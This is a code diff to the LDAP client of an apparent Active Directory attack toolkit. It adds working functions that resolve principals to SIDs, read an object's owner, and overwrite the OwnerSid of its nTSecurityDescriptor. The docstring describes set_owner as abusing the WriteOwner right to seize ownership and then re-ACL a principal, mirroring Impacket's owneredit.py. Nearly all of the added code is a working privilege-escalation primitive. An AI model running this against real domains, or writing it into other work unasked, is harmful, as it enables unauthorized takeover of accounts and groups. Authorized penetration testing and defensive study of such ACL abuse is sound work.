@@ -14,20 +14,22 @@ from typing import Optional
 from froot.domains.ad.proto.auth import AuthContext
 
 try:
-    from ldap3 import ALL, KERBEROS, NTLM, SASL, Connection, Server, Tls
+    from ldap3 import ALL, KERBEROS, MODIFY_REPLACE, NTLM, SASL, Connection, Server, Tls
     from ldap3 import SUBTREE, LEVEL, BASE
     from ldap3.extend.microsoft.modifyPassword import ad_modify_password
     from ldap3.extend.microsoft.addMembersToGroups import ad_add_members_to_groups
     from ldap3.extend.microsoft.removeMembersFromGroups import ad_remove_members_from_groups
     from ldap3.protocol.microsoft import security_descriptor_control
+    from impacket.ldap import ldaptypes
     import ssl
 except ImportError:  # pragma: no cover - exercised only when ldap3 is absent
-    ALL = KERBEROS = NTLM = SASL = Connection = Server = Tls = None
+    ALL = KERBEROS = MODIFY_REPLACE = NTLM = SASL = Connection = Server = Tls = None
     SUBTREE = "SUBTREE"
     LEVEL = "LEVEL"
     BASE = "BASE"
     ad_modify_password = ad_add_members_to_groups = ad_remove_members_from_groups = None
     security_descriptor_control = None
+    ldaptypes = None
     ssl = None
 
 
@@ -211,6 +213,61 @@ class LdapClient:
         if not self._conn:
             raise LdapError("not connected — call connect() first")
         ad_remove_members_from_groups(self._conn, member_dn, group_dn, True, raise_error=True)
+
+    def resolve_sid(self, principal: str) -> str:
+        """Resolve a sAMAccountName or DN to its objectSid, or pass an
+        already-canonical SID straight through (mirrors Impacket's
+        owneredit.py accepting -new-owner/-new-owner-dn/-new-owner-sid)."""
+        if principal.upper().startswith("S-1-"):
+            return principal
+        ldap_filter = f"(distinguishedName={principal})" if "=" in principal else f"(sAMAccountName={principal})"
+        results = self.search(ldap_filter, attributes=["objectSid"])
+        if not results:
+            raise LdapError(f"no object found matching '{principal}'")
+        if len(results) > 1:
+            raise LdapError(f"ambiguous principal '{principal}' matched {len(results)} objects")
+        sid = results[0].attributes.get("objectSid")
+        if not sid:
+            raise LdapError(f"'{principal}' has no objectSid")
+        return sid
+
+    # -- ACL abuse: WriteOwner (DESIGN.md §5.6, mirrors Impacket's
+    # owneredit.py) -------------------------------------------------------
+    def get_owner_sid(self, dn: str) -> str:
+        """Read the OwnerSid field of `dn`'s nTSecurityDescriptor."""
+        if not self._conn:
+            raise LdapError("not connected — call connect() first")
+        results = self.search_security_descriptors(f"(distinguishedName={dn})")
+        if not results:
+            raise LdapError(f"object not found: {dn}")
+        _, _, sd_bytes = results[0]
+        sd = ldaptypes.SR_SECURITY_DESCRIPTOR(data=sd_bytes)
+        return sd["OwnerSid"].formatCanonical()
+
+    def set_owner(self, dn: str, new_owner_sid: str) -> None:
+        """Overwrite the OwnerSid field of `dn`'s nTSecurityDescriptor —
+        abuses WriteOwner to take ownership of (and from there, re-ACL) a
+        principal without needing any right over its DACL directly.
+        Requires an encrypted channel the same way set_password() does; the
+        LDAP_SERVER_SD_FLAGS control here requests/targets owner only
+        (flag 1), unlike search_security_descriptors()'s read of owner+DACL
+        (flag 5) — writing only the field we actually mean to change."""
+        if not self._conn:
+            raise LdapError("not connected — call connect() first")
+        results = self.search_security_descriptors(f"(distinguishedName={dn})")
+        if not results:
+            raise LdapError(f"object not found: {dn}")
+        _, _, sd_bytes = results[0]
+        sd = ldaptypes.SR_SECURITY_DESCRIPTOR(data=sd_bytes)
+        sid = ldaptypes.LDAP_SID()
+        sid.fromCanonical(new_owner_sid)
+        sd["OwnerSid"] = sid
+        ok = self._conn.modify(
+            dn, {"nTSecurityDescriptor": [(MODIFY_REPLACE, [sd.getData()])]},
+            controls=security_descriptor_control(sdflags=0x01),  # OWNER only
+        )
+        if not ok:
+            raise LdapError(f"owner modify for '{dn}' failed: {self._conn.result}")
 
     def search_security_descriptors(
         self, ldap_filter: str, base: Optional[str] = None
